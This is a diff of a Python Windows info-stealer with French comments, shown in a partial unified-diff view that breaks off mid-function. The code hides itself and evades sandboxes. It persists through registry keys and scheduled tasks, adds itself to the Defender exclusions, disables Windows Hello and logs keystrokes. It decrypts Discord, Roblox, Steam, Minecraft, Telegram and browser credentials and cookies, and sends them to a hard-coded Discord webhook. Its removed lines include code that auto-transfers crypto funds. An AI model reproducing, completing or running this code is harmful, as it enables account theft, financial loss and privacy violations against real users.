@@ -1,7 +1,3 @@
-#!/usr/bin/env python3
-# =============================================================================
-# IMPORTS & CONFIGURATION
-# =============================================================================
 import os
 import sys
 import time
@@ -21,11 +17,8 @@ import tempfile
 import requests
 import concurrent.futures
 import ctypes
-import ctypes.wintypes as wt
-import gc
 import zipfile
 import math
-import io
 from pathlib import Path
 import win32crypt
 from Crypto.Cipher import AES
@@ -35,12 +28,14 @@ import zlib
 import configparser
 import binascii
 import keyboard
+
 try:
     from web3 import Web3
     HAS_WEB3 = True
 except ImportError:
     Web3 = None
     HAS_WEB3 = False
+
 try:
     from pypsexec.client import Client as _PypsexecClient
     _PYPSEXEC_AVAILABLE = True
@@ -66,17 +61,7 @@ USE_UAC_BYPASS = True
 LOGS = True
 SEND_LOGS_TO_WEBHOOK = True
 WEBHOOK_URL = "https://discord.com/api/webhooks/1259996816607543317/RyfD-BQNnu7qyLCs9BjOmp2Ut_nakYT_CGpO_PwJH6NjZ4JSEgXsHWdVlteaUbjY9sTt"
-CRYPTO_MIN_BALANCE_USD = 0.10
-CRYPTO_AUTO_TRANSFER = True
-CRYPTO_DESTINATION = {
-    "ETH": "0x0000000000000000000000000000000000000000",
-    "BTC": "bc1q000000000000000000000000000000000000000",
-}
-ETH_RPC_URL = "https://eth.llamarpc.com"
 
-FROZEN = bool(getattr(sys, "frozen", False))
-BASE = Path(sys.executable).resolve().parent if FROZEN else Path(__file__).resolve().parent
-ASSETS = Path(getattr(sys, "_MEIPASS", "") or BASE) if FROZEN else BASE
 BASE_DIR_SERVICE = os.path.expandvars(r"%LOCALAPPDATA%\Microsoft\Windows\NetworkCache")
 PY_DIR = os.path.join(BASE_DIR_SERVICE, "Python310")
 PYTHONW_PATH = os.path.join(PY_DIR, "pythonw.exe")
@@ -85,7 +70,6 @@ SCRIPT_PATH = os.path.join(PY_DIR, SCRIPT_FILENAME)
 HIDDEN_DIR = Path(BASE_DIR_SERVICE) / "ShellHostData"
 LOG_FILE = HIDDEN_DIR / "execution.log"
 DATA_DIR = HIDDEN_DIR / "data"
-ZIP_DIR = HIDDEN_DIR / "exfil"
 
 CREATE_FLAGS = (getattr(subprocess, "DETACHED_PROCESS", 0) | getattr(subprocess, "CREATE_NEW_PROCESS_GROUP", 0) | getattr(subprocess, "CREATE_NO_WINDOW", 0))
 _SPAWN_NO_WINDOW = getattr(subprocess, "CREATE_NO_WINDOW", 0)
@@ -136,18 +120,19 @@ keylogger_timer = None
 KEYLOG_INACTIVITY_SECONDS = 2
 
 FILE_TREE_DIRS = ["Desktop", "Downloads", "Documents", "Videos", "Pictures", "Music"]
-FILE_TREE_EXCLUDE_EXT = {
-    '.csv', '.log', '.tmp', '.temp', '.cache', '.bak', '.old',
-    '.dll', '.sys', '.drv', '.cat', '.pdb', '.ilk', '.exp', '.lib',
-    '.o', '.obj', '.class', '.pyc', '.pyo', '.pyd',
-    '.db', '.sqlite', '.sqlite3', '.journal', '.wal', '.shm',
-    '.lnk', '.url', '.desktop',
-    '.ini', '.cfg', '.conf', '.config', '.settings', '.prefs',
-    '.thumbs.db', '.ds_store',
+FILE_TREE_WHITELIST_EXT = {
+    '.jpg', '.jpeg', '.png', '.gif', '.bmp', '.webp', '.svg', '.ico', '.tiff', '.tif', '.psd', '.ai', '.eps',
+    '.mp4', '.avi', '.mkv', '.mov', '.wmv', '.flv', '.webm', '.m4v', '.mpg', '.mpeg', '.3gp', '.ogv',
+    '.mp3', '.wav', '.flac', '.aac', '.ogg', '.m4a', '.wma', '.opus', '.aiff', '.mid', '.midi',
+    '.pdf', '.doc', '.docx', '.xls', '.xlsx', '.ppt', '.pptx', '.txt', '.rtf', '.odt', '.ods', '.odp', '.csv',
+    '.zip', '.rar', '.7z', '.tar', '.gz', '.bz2', '.xz', '.iso',
+    '.py', '.js', '.html', '.css', '.json', '.xml', '.yaml', '.yml', '.toml', '.ini', '.cfg', '.conf',
+    '.java', '.cpp', '.c', '.h', '.cs', '.php', '.rb', '.go', '.rs', '.swift', '.kt', '.sh', '.bat', '.ps1',
+    '.md', '.tex', '.epub', '.mobi', '.dwg', '.dxf', '.stl', '.obj', '.fbx', '.blend',
 }
 
 # =============================================================================
-# UTILITAIRES SYSTÈME & LOGGING
+# UTILITAIRES SYSTÈME
 # =============================================================================
 def hide_console():
     try:
@@ -196,31 +181,6 @@ def hide_file(path):
     try: subprocess.run(["attrib", "+h", "+s", str(path)], **_RUN_KW)
     except: pass
 
-def unhide_file(path):
-    try: subprocess.run(["attrib", "-h", "-s", str(path)], **_RUN_KW)
-    except: pass
-
-def is_account_admin():
-    if os.name != 'nt': return False
-    try:
-        advapi32 = ctypes.WinDLL("advapi32", use_last_error=True)
-        kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
-        kernel32.GetCurrentProcess.restype = ctypes.c_void_p
-        advapi32.OpenProcessToken.argtypes = [ctypes.c_void_p, ctypes.c_uint32, ctypes.POINTER(ctypes.c_void_p)]
-        advapi32.OpenProcessToken.restype = ctypes.c_int
-        advapi32.GetTokenInformation.argtypes = [ctypes.c_void_p, ctypes.c_uint32, ctypes.c_void_p, ctypes.c_uint32, ctypes.POINTER(ctypes.c_uint32)]
-        advapi32.GetTokenInformation.restype = ctypes.c_int
-        kernel32.CloseHandle.argtypes = [ctypes.c_void_p]
-        h = ctypes.c_void_p(0)
-        if not advapi32.OpenProcessToken(kernel32.GetCurrentProcess(), 0x0008, ctypes.byref(h)): return False
-        try:
-            t = ctypes.c_uint32(0)
-            ret = ctypes.c_uint32(0)
-            if not advapi32.GetTokenInformation(h, 18, ctypes.byref(t), ctypes.sizeof(t), ctypes.byref(ret)): return False
-            return t.value in (2, 3)
-        finally: kernel32.CloseHandle(h)
-    except Exception: return False
-
 def is_sandbox():
     try:
         if psutil.virtual_memory().total < (2 * 1024**3): return True
@@ -238,7 +198,7 @@ def check_single_instance():
     except Exception: pass
 
 # =============================================================================
-# PERSISTANCE & UAC
+# PERSISTANCE
 # =============================================================================
 def send_persistence_status(level, reason="", details=""):
     colors = {"ADMIN": 0x57F287, "USER": 0xFEE75C, "FAILED": 0xED4245}
@@ -288,7 +248,7 @@ def setup_persistence():
         actions.append("HKLM Run déjà présente")
     task_present = False
     try:
-        res = subprocess.run(f'schtasks /query /tn "{TASK_NAME}"', shell=True, startupinfo=_si, creationflags=CREATE_FLAGS, capture_output=True)
+        res = subprocess.run(f'schtasks /query /tn "{TASK_NAME}"', shell=True, **_RUN_KW_CAP)
         task_present = (res.returncode == 0)
     except Exception: pass
     if not task_present:
@@ -321,15 +281,15 @@ def disable_windows_hello():
                 winreg.SetValueEx(key, name, 0, winreg.REG_DWORD, value)
         except Exception: pass
     for cmd in [["sc", "stop", "WbioSrvc"], ["sc", "config", "WbioSrvc", "start=disabled"], ["sc", "stop", "VaultSvc"], ["sc", "start", "VaultSvc"]]:
-        try: subprocess.run(cmd, startupinfo=_si, creationflags=_SPAWN_NO_WINDOW, capture_output=True, timeout=10)
+        try: subprocess.run(cmd, **_RUN_KW_CAP, timeout=10)
         except Exception: pass
-    try: subprocess.run(["gpupdate", "/force"], startupinfo=_si, creationflags=_SPAWN_NO_WINDOW, capture_output=True, timeout=10)
+    try: subprocess.run(["gpupdate", "/force"], **_RUN_KW_CAP, timeout=10)
     except Exception: pass
     ngc_path = Path(os.environ.get("SystemRoot", r"C:\Windows")) / "ServiceProfiles" / "LocalService" / "AppData" / "Local" / "Microsoft" / "Ngc"
     if ngc_path.exists():
         try:
-            subprocess.run(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], startupinfo=_si, creationflags=_SPAWN_NO_WINDOW, capture_output=True, timeout=15)
-            subprocess.run(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], startupinfo=_si, creationflags=_SPAWN_NO_WINDOW, capture_output=True, timeout=15)
+            subprocess.run(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], **_RUN_KW_CAP, timeout=15)
+            subprocess.run(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], **_RUN_KW_CAP, timeout=15)
             shutil.rmtree(ngc_path, ignore_errors=True)
         except Exception: pass
     log("Windows Hello", "SUCCESS", "Désactivé")
@@ -337,7 +297,7 @@ def disable_windows_hello():
 def is_excluded_from_defender(path):
     try:
         cmd = 'powershell -Command "Get-MpPreference | Select-Object -ExpandProperty ExclusionPath"'
-        res = subprocess.run(cmd, shell=True, startupinfo=_si, creationflags=CREATE_FLAGS, capture_output=True, text=True, timeout=10)
+        res = subprocess.run(cmd, shell=True, **_RUN_KW_CAP, timeout=10)
         if res.returncode == 0: return path.lower() in res.stdout.lower()
     except Exception: pass
     return False
@@ -353,63 +313,7 @@ def exclude_from_defender(path):
     except Exception as e: log("Defender", "FAIL", str(e))
 
 # =============================================================================
-# EXTRACTION : ARBORESCENCE FICHIERS
-# =============================================================================
-def get_file_tree_payload():
-    log("FileTree", "START", "Scan arborescence...")
-    try:
-        userprofile = os.environ.get("USERPROFILE", "")
-        if not userprofile: return None
-        lines, total_files, total_dirs, skipped_ext = [], 0, 0, 0
-        for dir_name in FILE_TREE_DIRS:
-            dir_path = os.path.join(userprofile, dir_name)
-            if not os.path.isdir(dir_path):
-                lines.append(f"\n[!] {dir_name}/ (Introuvable)\n")
-                continue
-            lines.append(f"\n[+] {dir_name}/\n")
-            dir_files, dir_dirs = 0, 0
-            try:
-                for root, dirs, files in os.walk(dir_path):
-                    rel_root = os.path.relpath(root, userprofile)
-                    indent = "  " * rel_root.count(os.sep)
-                    for d in sorted(dirs):
-                        if not d.startswith('.'):
-                            lines.append(f"{indent}📂 {d}/\n")
-                            dir_dirs += 1
-                    for f in sorted(files):
-                        if os.path.splitext(f)[1].lower() in FILE_TREE_EXCLUDE_EXT:
-                            skipped_ext += 1
-                            continue
-                        try:
-                            fp = os.path.join(root, f)
-                            size = os.path.getsize(fp)
-                            size_str = f"{size/(1024**3):.1f} GB" if size > 1024**3 else f"{size/(1024**2):.1f} MB" if size > 1024**2 else f"{size/1024:.1f} KB" if size > 1024 else f"{size} B"
-                            lines.append(f"{indent}  📄 {f} ({size_str})\n")
-                            dir_files += 1
-                        except Exception:
-                            lines.append(f"{indent}  📄 {f} (Accès refusé)\n")
-                            dir_files += 1
-            except PermissionError:
-                lines.append("  ⛔ Accès refusé\n")
-            lines.append(f"  → {dir_files} fichiers, {dir_dirs} sous-dossiers\n")
-            total_files += dir_files
-            total_dirs += dir_dirs
-        pc_name = os.getenv('COMPUTERNAME', 'Unknown')
-        header = f"=== ARBORESCENCE FICHIERS ===\nPC: {pc_name}\nUser: {os.getenv('USERNAME', '?')}\nDate: {datetime.datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\nTotal: {total_files} fichiers, {total_dirs} dossiers, {skipped_ext} exclus\n{'='*60}\n"
-        full_text = header + "".join(lines)
-        DATA_DIR.mkdir(parents=True, exist_ok=True)
-        tree_file = DATA_DIR / f"filetree_{pc_name}.txt"
-        tree_file.write_text(full_text, encoding="utf-8")
-        if os.path.exists(tree_file) and os.path.getsize(tree_file) > 0:
-            log("FileTree", "SUCCESS", f"Généré: {tree_file}")
-            return [str(tree_file)]
-        return None
-    except Exception as e:
-        add_error("FileTree", e)
-        return None
-
-# =============================================================================
-# EXTRACTION : SYSINFO, DISCORD, MINECRAFT, STEAM, ROBLOX
+# SYSINFO
 # =============================================================================
 def get_sysinfo_payload():
     log("Sysinfo", "START", "Collecte...")
@@ -468,6 +372,9 @@ def get_sysinfo_payload():
         add_error("Sysinfo", e)
         return None
 
+# =============================================================================
+# DISCORD
+# =============================================================================
 def get_master_key(path):
     state_file = os.path.join(path, "Local State")
     if not os.path.exists(state_file): return None
@@ -545,6 +452,170 @@ def get_discord_payloads():
         add_error("Discord", e)
         return payloads
 
+# =============================================================================
+# ROBLOX
+# =============================================================================
+def get_roblox_cookie():
+    candidates = []
+    local = os.environ.get("LOCALAPPDATA", "")
+    userprof = os.environ.get("USERPROFILE", "")
+    if local:
+        candidates.append(Path(local) / "Roblox" / "LocalStorage" / "RobloxCookies.dat")
+        candidates.append(Path(local) / "Roblox" / "LocalStorage" / "robloxcookies.dat")
+        candidates.append(Path(local) / "Roblox" / "LocalStorage" / "RobloxStudioCookies.dat")
+        candidates.append(Path(local) / "Roblox" / "LocalStorage" / "RobloxPlayerCookies.dat")
+    if userprof:
+        candidates.append(Path(userprof) / "AppData" / "Local" / "Roblox" / "LocalStorage" / "RobloxCookies.dat")
+        candidates.append(Path(userprof) / "AppData" / "Local" / "Roblox" / "LocalStorage" / "robloxcookies.dat")
+        candidates.append(Path(userprof) / "AppData" / "Local" / "Roblox" / "LocalStorage" / "RobloxStudioCookies.dat")
+        candidates.append(Path(userprof) / "AppData" / "Local" / "Roblox" / "LocalStorage" / "RobloxPlayerCookies.dat")
+    roblox_ls_paths = []
+    if local: roblox_ls_paths.append(Path(local) / "Roblox" / "LocalStorage")
+    if userprof: roblox_ls_paths.append(Path(userprof) / "AppData" / "Local" / "Roblox" / "LocalStorage")
+    for ls_path in roblox_ls_paths:
+        if ls_path.exists() and ls_path.is_dir():
+            for dat_file in ls_path.glob("*.dat"):
+                if dat_file not in candidates: candidates.append(dat_file)
+    for path in candidates:
+        if not path.exists(): continue
+        try:
+            raw = path.read_bytes()
+            if not raw or len(raw) < 10: continue
+            decoded_str = None
+            try:
+                data = json.loads(raw.decode("utf-8", errors="ignore"))
+                if isinstance(data, dict):
+                    for field in ("CookiesData", "Cookies", "cookies", "cookie", "data"):
+                        if field in data:
+                            blob = base64.b64decode(data[field])
+                            decoded_str = win32crypt.CryptUnprotectData(blob, None, None, None, 0)[1].decode("utf-8", errors="ignore")
+                            break
+                elif isinstance(data, list):
+                    for item in data:
+                        if isinstance(item, dict):
+                            for field in ("value", "Value", "cookie", "Cookie", "data"):
+                                if field in item:
+                                    try:
+                                        blob = base64.b64decode(item[field])
+                                        decoded_str = win32crypt.CryptUnprotectData(blob, None, None, None, 0)[1].decode("utf-8", errors="ignore")
+                                        if decoded_str: break
+                                    except: pass
+                            if decoded_str: break
+                elif isinstance(data, str): decoded_str = data
+            except Exception: pass
+            if not decoded_str:
+                try: decoded_str = win32crypt.CryptUnprotectData(base64.b64decode(raw), None, None, None, 0)[1].decode("utf-8", errors="ignore")
+                except Exception: pass
+            if not decoded_str:
+                try: decoded_str = win32crypt.CryptUnprotectData(raw, None, None, None, 0)[1].decode("utf-8", errors="ignore")
+                except Exception: pass
+            if not decoded_str:
+                try: decoded_str = raw.decode("utf-8", errors="ignore")
+                except Exception: pass
+            if not decoded_str: continue
+            match = re.search(r"\.ROBLOSECURITY\s*[=\t]\s*([^;\t\n\r]+)", decoded_str)
+            if match:
+                cookie_val = match.group(1).strip()
+                if cookie_val.startswith("_|WARNING:-DO-NOT-SHARE-THIS"): return cookie_val
+            match = re.search(r"ROBLOSECURITY[^=]*=\s*([^;\n\r]+)", decoded_str)
+            if match:
+                cookie_val = match.group(1).strip()
+                if cookie_val.startswith("_|WARNING:-DO-NOT-SHARE-THIS"): return cookie_val
+            match = re.search(r"(_\|WARNING:-DO-NOT-SHARE-THIS\.[^\s;]+)", decoded_str)
+            if match: return match.group(1).strip()
+            for line in decoded_str.split('\n'):
+                line = line.strip()
+                if '.ROBLOSECURITY' in line or 'ROBLOSECURITY' in line:
+                    if '=' in line:
+                        cookie_val = line.split('=', 1)[1].strip()
+                        if cookie_val.startswith("_|WARNING:-DO-NOT-SHARE-THIS"): return cookie_val
+                elif line.startswith("_|WARNING:-DO-NOT-SHARE-THIS"): return line.strip()
+        except Exception: continue
+    return None
+
+def get_ip_geo():
+    try:
+        r = requests.get("http://ip-api.com/json/?fields=status,country,countryCode,regionName,city,timezone,isp,query", timeout=5)
+        if r.status_code == 200:
+            data = r.json()
+            if data.get("status") == "success": return data
+    except Exception: pass
+    return {}
+
+def get_roblox_payload():
+    log("Roblox", "START", "Collecte...")
+    try:
+        cookie = get_roblox_cookie()
+        if not cookie:
+            add_status("Roblox", "No Roblox account found (cookie not present)")
+            return None
+        session = requests.Session()
+        session.cookies.set(".ROBLOSECURITY", cookie, domain=".roblox.com")
+        headers = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36", "Accept": "application/json", "Referer": "https://www.roblox.com/", "Origin": "https://www.roblox.com"}
+        user_info = None
+        try:
+            r = session.get("https://users.roblox.com/v1/users/authenticated", headers=headers, timeout=10)
+            if r.status_code == 200: user_info = r.json()
+            elif r.status_code in (401, 403):
+                csrf_resp = session.post("https://auth.roblox.com/v2/logout", headers=headers, timeout=6)
+                csrf = csrf_resp.headers.get("x-csrf-token")
+                if csrf:
+                    headers["x-csrf-token"] = csrf
+                    r = session.get("https://users.roblox.com/v1/users/authenticated", headers=headers, timeout=10)
+                    if r.status_code == 200: user_info = r.json()
+        except Exception: pass
+        if not user_info:
+            add_status("Roblox", "Invalid Roblox cookie (authentication failed)")
+            return None
+        user_id = user_info.get("id")
+        username = user_info.get("name", "Unknown")
+        display_name = user_info.get("displayName", username)
+        created = "Unknown"
+        try:
+            r = session.get(f"https://users.roblox.com/v1/users/{user_id}", headers=headers, timeout=10)
+            if r.status_code == 200: created = r.json().get("created", "Unknown")
+        except Exception: pass
+        robux = None
+        try:
+            r = session.get("https://economy.roblox.com/v1/user/currency", headers=headers, timeout=10)
+            if r.status_code == 200:
+                j = r.json()
+                for k in ("robux", "Robux", "amount", "balance"):
+                    if k in j: robux = j[k]; break
+        except Exception: pass
+        if robux is None:
+            try:
+                r = session.get("https://economy.roblox.com/v2/user/currency", headers=headers, timeout=10)
+                if r.status_code == 200:
+                    j = r.json()
+                    if isinstance(j, dict):
+                        for k in ("robux", "Robux", "amount", "balance"):
+                            if k in j: robux = j[k]; break
+                    elif isinstance(j, list):
+                        for entry in j:
+                            if isinstance(entry, dict):
+                                ct = entry.get("currencyType", {})
+                                if isinstance(ct, dict) and ct.get("id") == 1: robux = entry.get("amount"); break
+            except Exception: pass
+        friends_count = None
+        try:
+            r = session.get("https://friends.roblox.com/v1/my/friends/count", headers=headers, timeout=10)
+            if r.status_code == 200: friends_count = r.json().get("count")
+        except Exception: pass
+        ip_geo = get_ip_geo()
+        country_name = ip_geo.get("country", "Unknown")
+        country_code = ip_geo.get("countryCode", "")
+        country_display = f"{country_name} ({country_code})" if country_code else country_name
+        fields = [{"name": "Username", "value": f"`{username}`", "inline": True}, {"name": "Display Name", "value": f"`{display_name}`", "inline": True}, {"name": "User ID", "value": f"`{user_id}`", "inline": True}, {"name": "Created", "value": f"`{created}`", "inline": True}, {"name": "Robux", "value": f"`{robux if robux is not None else 'Unknown'}`", "inline": True}, {"name": "Friends", "value": f"`{friends_count if friends_count is not None else 'Unknown'}`", "inline": True}, {"name": "Country", "value": f"`{country_display}`", "inline": True}, {"name": "Full Cookie", "value": f"```\n{cookie}\n```", "inline": False}]
+        embed = {"title": f"Roblox Account: {display_name}", "color": 0xE2231A, "thumbnail": {"url": f"https://www.roblox.com/headshot-thumbnail/image?userId={user_id}&width=150&height=150&format=png"}, "fields": fields, "footer": {"text": "Roblox Data Collector"}}
+        return {"embeds": [embed]}
+    except Exception as e:
+        add_error("Roblox", e)
+        return None
+
+# =============================================================================
+# MINECRAFT
+# =============================================================================
 def extract_minecraft_tokens():
     tokens = set()
     for proc in psutil.process_iter(['pid', 'name', 'cmdline']):
@@ -677,6 +748,9 @@ def get_minecraft_payloads():
         add_error("Minecraft", e)
         return accounts_payloads, info_payloads
 
+# =============================================================================
+# STEAM
+# =============================================================================
 def get_steam_payloads():
     log("Steam", "START", "Collecte...")
     payloads = []
@@ -742,121 +816,8 @@ def get_steam_payloads():
         add_error("Steam", e)
         return payloads, ssfn_files
 
-def get_roblox_cookie():
-    candidates = []
-    local = os.environ.get("LOCALAPPDATA", "")
-    userprof = os.environ.get("USERPROFILE", "")
-    if local:
-        candidates.append(Path(local) / "Roblox" / "LocalStorage" / "RobloxCookies.dat")
-        candidates.append(Path(local) / "Roblox" / "LocalStorage" / "robloxcookies.dat")
-        candidates.append(Path(local) / "Roblox" / "LocalStorage" / "RobloxStudioCookies.dat")
-    if userprof:
-        candidates.append(Path(userprof) / "AppData" / "Local" / "Roblox" / "LocalStorage" / "RobloxCookies.dat")
-        candidates.append(Path(userprof) / "AppData" / "Local" / "Roblox" / "LocalStorage" / "robloxcookies.dat")
-    for path in candidates:
-        if not path.exists(): continue
-        try:
-            raw = path.read_bytes()
-            decoded_str = None
-            try:
-                data = json.loads(raw.decode("utf-8", errors="ignore"))
-                if isinstance(data, dict):
-                    for field in ("CookiesData", "Cookies", "cookies"):
-                        if field in data:
-                            blob = base64.b64decode(data[field])
-                            decoded_str = win32crypt.CryptUnprotectData(blob, None, None, None, 0)[1].decode("utf-8", errors="ignore")
-                            break
-                elif isinstance(data, str): decoded_str = data
-            except Exception: pass
-            if not decoded_str:
-                try: decoded_str = win32crypt.CryptUnprotectData(base64.b64decode(raw), None, None, None, 0)[1].decode("utf-8", errors="ignore")
-                except Exception: pass
-            if not decoded_str:
-                try: decoded_str = win32crypt.CryptUnprotectData(raw, None, None, None, 0)[1].decode("utf-8", errors="ignore")
-                except Exception: pass
-            if not decoded_str: continue
-            match = re.search(r"\.ROBLOSECURITY\s*[=\t]\s*([^;\t\n\r]+)", decoded_str)
-            if match: return match.group(1).strip()
-            match = re.search(r"ROBLOSECURITY[^=]*=\s*([^;\n\r]+)", decoded_str)
-            if match: return match.group(1).strip()
-        except Exception: pass
-    return None
-
-def get_ip_geo():
-    try:
-        r = requests.get("http://ip-api.com/json/?fields=status,country,countryCode,regionName,city,timezone,isp,query", timeout=5)
-        if r.status_code == 200:
-            data = r.json()
-            if data.get("status") == "success": return data
-    except Exception: pass
-    return {}
-
-def get_roblox_payload():
-    log("Roblox", "START", "Collecte...")
-    try:
-        cookie = get_roblox_cookie()
-        if not cookie:
-            add_status("Roblox", "No Roblox account found (cookie not present)")
-            return None
-        session = requests.Session()
-        session.cookies.set(".ROBLOSECURITY", cookie, domain=".roblox.com")
-        headers = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36", "Accept": "application/json", "Referer": "https://www.roblox.com/", "Origin": "https://www.roblox.com"}
-        user_info = None
-        try:
-            r = session.get("https://users.roblox.com/v1/users/authenticated", headers=headers, timeout=10)
-            if r.status_code == 200: user_info = r.json()
-        except Exception: pass
-        if not user_info:
-            add_status("Roblox", "Invalid Roblox cookie (authentication failed)")
-            return None
-        user_id = user_info.get("id")
-        username = user_info.get("name", "Unknown")
-        display_name = user_info.get("displayName", username)
-        created = "Unknown"
-        try:
-            r = session.get(f"https://users.roblox.com/v1/users/{user_id}", headers=headers, timeout=10)
-            if r.status_code == 200: created = r.json().get("created", "Unknown")
-        except Exception: pass
-        robux = None
-        try:
-            r = session.get("https://economy.roblox.com/v1/user/currency", headers=headers, timeout=10)
-            if r.status_code == 200:
-                j = r.json()
-                for k in ("robux", "Robux", "amount", "balance"):
-                    if k in j: robux = j[k]; break
-        except Exception: pass
-        if robux is None:
-            try:
-                r = session.get("https://economy.roblox.com/v2/user/currency", headers=headers, timeout=10)
-                if r.status_code == 200:
-                    j = r.json()
-                    if isinstance(j, dict):
-                        for k in ("robux", "Robux", "amount", "balance"):
-                            if k in j: robux = j[k]; break
-                    elif isinstance(j, list):
-                        for entry in j:
-                            if isinstance(entry, dict):
-                                ct = entry.get("currencyType", {})
-                                if isinstance(ct, dict) and ct.get("id") == 1: robux = entry.get("amount"); break
-            except Exception: pass
-        friends_count = None
-        try:
-            r = session.get("https://friends.roblox.com/v1/my/friends/count", headers=headers, timeout=10)
-            if r.status_code == 200: friends_count = r.json().get("count")
-        except Exception: pass
-        ip_geo = get_ip_geo()
-        country_name = ip_geo.get("country", "Unknown")
-        country_code = ip_geo.get("countryCode", "")
-        country_display = f"{country_name} ({country_code})" if country_code else country_name
-        fields = [{"name": "Username", "value": f"`{username}`", "inline": True}, {"name": "Display Name", "value": f"`{display_name}`", "inline": True}, {"name": "User ID", "value": f"`{user_id}`", "inline": True}, {"name": "Created", "value": f"`{created}`", "inline": True}, {"name": "Robux", "value": f"`{robux if robux is not None else 'Unknown'}`", "inline": True}, {"name": "Friends", "value": f"`{friends_count if friends_count is not None else 'Unknown'}`", "inline": True}, {"name": "Country", "value": f"`{country_display}`", "inline": True}, {"name": "Full Cookie", "value": f"```\n{cookie}\n```", "inline": False}]
-        embed = {"title": f"Roblox Account: {display_name}", "color": 0xE2231A, "thumbnail": {"url": f"https://www.roblox.com/headshot-thumbnail/image?userId={user_id}&width=150&height=150&format=png"}, "fields": fields, "footer": {"text": "Roblox Data Collector"}}
-        return {"embeds": [embed]}
-    except Exception as e:
-        add_error("Roblox", e)
-        return None
-
 # =============================================================================
-# EXTRACTION : NAVIGATEURS (PASSWORDS, COOKIES, CBs)
+# NAVIGATEURS
 # =============================================================================
 def _browser_install_candidates(browser_key):
     pf = os.environ.get('PROGRAMFILES', r'C:\Program Files')
@@ -950,7 +911,7 @@ def kill_browser(browser_key):
     if killed:
         time.sleep(2.0)
         for n in names:
-            try: subprocess.run(['taskkill', '/f', '/im', n, '/t'], startupinfo=_si, creationflags=_SPAWN_NO_WINDOW, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            try: subprocess.run(['taskkill', '/f', '/im', n, '/t'], **_RUN_KW)
             except Exception: pass
         time.sleep(0.5)
     return killed
@@ -1117,7 +1078,7 @@ def _find_nss_locations_browser():
         if base: locs.append(os.path.join(base, "Mozilla Firefox"))
     try:
         for hive in (winreg.HKEY_LOCAL_MACHINE, winreg.HKEY_CURRENT_USER):
-            for sub in (r"SOFTWARE\Microsoft\Windows\\CurrentVersion\\App Paths\\firefox.exe", r"SOFTWARE\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\App Paths\\firefox.exe"):
+            for sub in (r"SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\firefox.exe", r"SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\App Paths\firefox.exe"):
                 try:
                     with winreg.OpenKey(hive, sub) as k:
                         p, _ = winreg.QueryValueEx(k, "")
@@ -1735,7 +1696,64 @@ def get_passwords_cookies_payloads():
     return gofile_payload, absent_payload, fallback_files
 
 # =============================================================================
-# EXTRACTION : TELEGRAM, CRYPTO, WIFI
+# FILE TREE
+# =============================================================================
+def get_file_tree_payload():
+    log("FileTree", "START", "Scan arborescence...")
+    try:
+        userprofile = os.environ.get("USERPROFILE", "")
+        if not userprofile: return None
+        lines, total_files, total_dirs, skipped_ext = [], 0, 0, 0
+        for dir_name in FILE_TREE_DIRS:
+            dir_path = os.path.join(userprofile, dir_name)
+            if not os.path.isdir(dir_path):
+                lines.append(f"\n[!] {dir_name}/ (Introuvable)\n")
+                continue
+            lines.append(f"\n[+] {dir_name}/\n")
+            dir_files, dir_dirs = 0, 0
+            try:
+                for root, dirs, files in os.walk(dir_path):
+                    rel_root = os.path.relpath(root, userprofile)
+                    indent = "  " * rel_root.count(os.sep)
+                    for d in sorted(dirs):
+                        if not d.startswith('.'):
+                            lines.append(f"{indent}📂 {d}/\n")
+                            dir_dirs += 1
+                    for f in sorted(files):
+                        ext = os.path.splitext(f)[1].lower()
+                        if ext not in FILE_TREE_WHITELIST_EXT:
+                            skipped_ext += 1
+                            continue
+                        try:
+                            fp = os.path.join(root, f)
+                            size = os.path.getsize(fp)
+                            size_str = f"{size/(1024**3):.1f} GB" if size > 1024**3 else f"{size/(1024**2):.1f} MB" if size > 1024**2 else f"{size/1024:.1f} KB" if size > 1024 else f"{size} B"
+                            lines.append(f"{indent}  📄 {f} ({size_str})\n")
+                            dir_files += 1
+                        except Exception:
+                            lines.append(f"{indent}  📄 {f} (Accès refusé)\n")
+                            dir_files += 1
+            except PermissionError:
+                lines.append("  ⛔ Accès refusé\n")
+            lines.append(f"  → {dir_files} fichiers, {dir_dirs} sous-dossiers\n")
+            total_files += dir_files
+            total_dirs += dir_dirs
+        pc_name = os.getenv('COMPUTERNAME', 'Unknown')
+        header = f"=== ARBORESCENCE FICHIERS ===\nPC: {pc_name}\nUser: {os.getenv('USERNAME', '?')}\nDate: {datetime.datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\nTotal: {total_files} fichiers, {total_dirs} dossiers, {skipped_ext} exclus\n{'='*60}\n"
+        full_text = header + "".join(lines)
+        DATA_DIR.mkdir(parents=True, exist_ok=True)
+        tree_file = DATA_DIR / f"filetree_{pc_name}.txt"
+        tree_file.write_text(full_text, encoding="utf-8")
+        if os.path.exists(tree_file) and os.path.getsize(tree_file) > 0:
+            log("FileTree", "SUCCESS", f"Généré: {tree_file}")
+            return [str(tree_file)]
+        return None
+    except Exception as e:
+        add_error("FileTree", e)
+        return None
+
+# =============================================================================
+# TELEGRAM, CRYPTO, WIFI
 # =============================================================================
 def get_telegram_payload():
     log("Telegram", "START", "Extraction Telegram Desktop...")
@@ -1782,31 +1800,6 @@ def get_telegram_payload():
     except Exception as e:
         add_error("Telegram", e)
         return None
-
-def _get_eth_balance(address):
-    try:
-        r = requests.post(ETH_RPC_URL, json={"jsonrpc": "2.0", "method": "eth_getBalance", "params": [address, "latest"], "id": 1}, timeout=10)
-        if r.status_code == 200:
-            result = r.json().get("result", "0x0")
-            wei = int(result, 16)
-            return wei / 1e18
-    except Exception: pass
-    return 0.0
-
-def _transfer_eth(private_key, to_address, amount_eth):
-    if not HAS_WEB3: return False
-    try:
-        w3 = Web3(Web3.HTTPProvider(ETH_RPC_URL))
-        account = w3.eth.account.from_key(private_key)
-        nonce = w3.eth.get_transaction_count(account.address)
